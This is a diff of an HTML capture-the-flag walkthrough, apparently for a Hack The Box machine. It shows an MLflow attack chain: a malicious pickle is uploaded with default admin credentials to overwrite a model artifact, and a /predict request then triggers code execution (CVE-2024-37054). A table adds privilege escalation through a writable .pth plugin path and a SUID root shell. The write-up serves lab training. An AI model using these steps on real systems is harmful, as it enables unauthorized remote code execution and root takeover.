@@ -1344,10 +1344,10 @@ class Shell:
 
 with open('evil.pkl', 'wb') as f:
     f.write(pickle.dumps(Shell()))</code></pre>
-<p><strong>Step 4: Overwrite python_model.pkl via the artifacts API.</strong> Upload <code>evil.pkl</code> to replace the legitimate serialized model artifact for <code>################</code>:</p>
+<p><strong>Step 4: Overwrite python_model.pkl via the artifacts API.</strong> Upload <code>evil.pkl</code> to replace the legitimate serialized model artifact for <code>541c75aeaaf344e2af06bea0--------</code>:</p>
 <pre class="term"><code><span class="p">$</span> curl -X PUT --data-binary @evil.pkl \
   -H "Content-Type: application/octet-stream" \
-  "http://admin:password@models.smarthire.htb/api/2.0/mlflow-artifacts/artifacts/0/################/artifacts/model/python_model.pkl"</code></pre>
+  "http://admin:password@models.smarthire.htb/api/2.0/mlflow-artifacts/artifacts/0/541c75aeaaf344e2af06bea0--------/artifacts/model/python_model.pkl"</code></pre>
 <p><strong>Step 5: Trigger deserialization via /predict.</strong> Send an authenticated request to <code>/predict</code> on <code>smarthire.htb</code> using your session cookie. Handling the request makes the application call <code>mlflow.pyfunc.load_model()</code>, which unpickles the replaced <code>python_model.pkl</code> and triggers <code>Shell.__reduce__()</code>:</p>
 <pre class="term"><code><span class="p">$</span> curl -b "session=################" -X POST http://smarthire.htb/predict</code></pre>
 <p><strong>Result:</strong> code execution lands as <code>svcweb</code> (uid=1000, member of <code>mlflowweb</code> and <code>devs</code>).</p>
@@ -1387,7 +1387,7 @@ with open('evil.pkl', 'wb') as f:
 <tr><th>Phase</th><th>Command / technique</th><th>Purpose</th></tr>
 <tr><td>Subdomain fuzzing</td><td><code>ffuf -w ... -u http://smarthire.htb -H "Host: FUZZ.smarthire.htb" -ac</code></td><td>Discover <code>models.smarthire.htb</code></td></tr>
 <tr><td>MLflow auth</td><td><code>curl -u admin:password http://models.smarthire.htb/</code></td><td>Access MLflow 2.14.1 UI &amp; API</td></tr>
-<tr><td>Run lookup</td><td><code>POST /api/2.0/mlflow/runs/search</code> + jq</td><td>Retrieve target <code>################</code></td></tr>
+<tr><td>Run lookup</td><td><code>POST /api/2.0/mlflow/runs/search</code> + jq</td><td>Retrieve target <code>541c75aeaaf344e2af06bea0--------</code></td></tr>
 <tr><td>Pickle RCE</td><td><code>PUT .../python_model.pkl</code> + <code>POST /predict</code></td><td>Trigger <a href="https://nvd.nist.gov/vuln/detail/CVE-2024-37054" rel="noopener">CVE-2024-37054</a> as <code>svcweb</code></td></tr>
 <tr><td>Privesc check</td><td><code>sudo -l</code> &rarr; <code>/opt/tools/mlflow_ctl/mlflowctl.py</code></td><td>Spot NOPASSWD rule &amp; <code>site.addsitedir()</code></td></tr>
 <tr><td>Privesc exploit</td><td>write <code>.pth</code> in <code>plugins/dev/</code> &rarr; <code>sudo ... mlflowctl.py status</code></td><td>Escalate to root via SUID <code>/tmp/rootbash</code></td></tr>
